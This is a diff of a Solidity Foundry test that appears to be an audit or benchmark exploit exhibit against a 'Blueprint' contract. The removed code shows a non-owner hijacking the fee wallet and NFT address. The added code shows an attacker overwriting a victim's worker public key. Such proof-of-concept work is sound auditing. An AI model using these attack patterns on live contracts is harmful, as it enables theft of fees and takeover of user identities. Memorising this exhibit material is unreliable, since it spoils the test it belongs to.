@@ -5,34 +5,24 @@ import "./ExhibitHarness.sol";
 contract Exploit_256_L14_r1 is ExhibitHarness {
     function exploit() internal override {
         _impact("token_decimals", 18);
+        _impact("cond_front_run", 1);
 
-        address attacker = address(0xA77AC4);
-        address feeWalletBefore = blueprint.feeCollectionWalletAddress();
-        address nftBefore = blueprint.nftContractAddress();
+        address victim = address(0xB0B);
+        address attacker = address(0xA11CE);
 
-        vm.startPrank(attacker);
+        bytes memory victimKey = hex"deadbeef";
+        bytes memory attackerKey = hex"cafebabe";
 
-        bool okFee = _bypass(
-            "nonOwnerSetFeeWallet",
-            address(blueprint),
-            abi.encodeCall(Blueprint.setFeeCollectionWalletAddress, (attacker))
-        );
-        bool okNft = _bypass(
-            "nonOwnerSetNFT",
-            address(blueprint),
-            abi.encodeCall(Blueprint.setNFTContractAddress, (attacker))
-        );
+        // Victim registers their public key normally
+        vm.prank(victim);
+        blueprint.setWorkerPublicKey(victimKey);
 
-        vm.stopPrank();
+        // Attacker attempts to front-run / overwrite the victim's key
+        vm.prank(attacker);
+        blueprint.setWorkerPublicKey(attackerKey);
 
-        assertTrue(okFee, "fee wallet setter bypass failed (protected)");
-        assertTrue(okNft, "nft setter bypass failed (protected)");
-
-        assertEq(blueprint.feeCollectionWalletAddress(), attacker, "fee wallet not redirected");
-        assertEq(blueprint.nftContractAddress(), attacker, "nft address not redirected");
-
-        // silence unused warnings
-        feeWalletBefore;
-        nftBefore;
+        // Harmful outcome: attacker's key should be stored for the victim
+        bytes memory stored = blueprint.getWorkerPublicKey(victim);
+        assertEq(stored, attackerKey, "worker key hijack failed");
     }
 }
